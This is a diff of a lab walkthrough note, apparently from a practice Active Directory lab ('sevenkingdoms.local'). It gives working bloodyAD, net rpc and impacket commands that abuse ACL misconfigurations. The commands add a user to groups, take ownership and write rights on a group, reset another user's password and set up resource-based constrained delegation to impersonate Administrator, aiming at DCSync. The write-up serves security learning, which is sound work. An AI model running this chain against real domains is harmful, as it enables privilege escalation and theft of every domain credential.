@@ -69,4 +69,103 @@ and get access!
 ![[Pasted image 20261216150553.png]]
 
 
-tyron has the ability to write himself into the small council group
+tyron has the ability to write himself into the small council group, so lets do it. 
+
+
+```
+bloodyAD --host 192.168.56.10 -d sevenkingdoms.local -u tyron.lannister -p 'Fak3P@ssword' add groupMember "Small Council" tyron.lannister
+```
+
+![[Pasted image 20261218194737.png]]
+
+Ok, added! Moving down the chain, we can see small council has the rights to add a member to another group. 
+
+
+![[Pasted image 20261218194745.png]]
+
+
+```
+net rpc group addmem "DragonStone" "tyron.lannister" -U "sevenkingdoms.local"/"tyron.lannister"%"Fak3P@ssword" -S "192.168.56.10"
+```
+
+![[Pasted image 20261218194941.png]]
+
+
+Continuing...
+
+
+![[Pasted image 20261218195006.png]]
+
+This is a 3 step process for exploiting this misconfiguration. We must:
+1. Make ourselves the owner of Kingsguard
+2. Grant ourselves a useful permission on it
+3. Add ourselves as a member of the group
+
+First we make ourselves the owner:
+```
+impacket-owneredit -action write -new-owner 'tyron.lannister' -target 'KINGSGUARD' 'sevenkingdoms.local'/'tyron.lannister':'Fak3P@ssword' -dc-ip '192.168.56.10'
+```
+![[Pasted image 20261218195948.png]]
+
+Second we grant ourselves permissions on it:
+```
+impacket-dacledit -action 'write' -rights 'WriteMembers' -principal 'tyron.lannister' -target-dn 'CN=KINGSGUARD,OU=CROWNLANDS,DC=SEVENKINGDOMS,DC=LOCAL' 'sevenkingdoms.local'/'tyron.lannister':'Fak3P@ssword'
+```
+![[Pasted image 20261218200211.png]]
+
+Now we can add ourselves to the group, the same way we did earlier with `bloodyad`
+
+```
+bloodyad --host 192.168.56.10 -d sevenkingdoms.local -u tyron.lannister -p 'Fak3P@ssword' add groupMember "Kingsguard" tyron.lannister
+```
+![[Pasted image 20261218200301.png]]
+
+
+
+Okay, next chain we have GenericAll permissions on `stannis.baratheon`, so lets change their password. 
+
+![[Pasted image 20261218200334.png]]
+
+```
+net rpc password "stannis.baratheon" "Fak3P@ssword" -U "sevenkingdoms.local"/"tyron.lannister"%"Fak3P@ssword" -S "192.168.56.10"
+```
+![[Pasted image 20261218200538.png]]
+
+
+Onto our last chain, yay!
+
+![[Pasted image 20261218201112.png]]
+
+
+Stannis has genericall permissions against the DC computer. The way we exploit this is by making ourselves authenticate as the computer. Once we act as the computer, we can simply DCSync, get every hash in the domain and root it. So lets do it!
+
+
+We do this in 3 steps
+
+
+1. We create an attacker-controlled computer account and add it via impacket's `addcomputer.py` script.
+
+```
+impacket-addcomputer -method LDAPS -computer-name "KALI-ATTACKER$" -computer-pass "Fak3P@ssword" -dc-ip 192.168.56.10 'sevenkingdoms.local/stannis.baratheon:Fak3P@ssword'
+```
+![[Pasted image 20261218201824.png]]
+
+We arent adding anything to the domain yet, just creating on our local system.
+
+
+2. Configure the target object so the attacker-controlled computer delegates to it. 
+
+```
+impacket-rbcd -delegate-from 'KALI-ATTACKER$' -delegate-to "KINGSLANDING$" -action write -dc-ip 192.168.56.10 'sevenkingdoms.local/stannis.baratheon:Fak3P@ssword'
+```
+![[Pasted image 20261218202015.png]]
+
+
+
+3. Get the service ticket for the service name we want to pretend to be admin for. 
+
+```
+impacket-getST -spn 'cifs/kingslanding.sevenkingdoms.local' -impersonate 'Administrator' -dc-ip 192.168.56.10 'sevenkingdoms.local/KALI-ATTACKER$:Fak3P@ssword'
+```
+
+![[Pasted image 20261218202131.png]]
